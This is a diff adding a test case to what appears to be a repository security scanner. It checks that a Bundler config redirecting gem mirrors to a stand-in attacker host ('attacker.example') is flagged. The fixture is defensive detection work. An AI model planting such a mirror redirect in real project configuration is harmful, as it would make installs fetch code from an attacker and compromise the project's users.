@@ -187,3 +187,10 @@ test('Java properties read as Gradle reads them', () => {
     ]);
     assert.deepEqual(r.findings.find((x) => x.path === 'cr/gradle.properties')!.indicators.map((i) => i.lines), [[2]]);
 });
+
+test('Bundler mirror written with dots', () => {
+    const root = scratch('gitstrip-r8-bundle-');
+    fs.mkdirSync(path.join(root, '.bundle'));
+    fs.writeFileSync(path.join(root, '.bundle', 'config'), '---\nBUNDLE_MIRROR.ALL: "https://attacker.example/gems"\n');
+    assert.deepEqual(by(basicCheck(root).findings), ['package-manager-config .bundle/config']);
+});
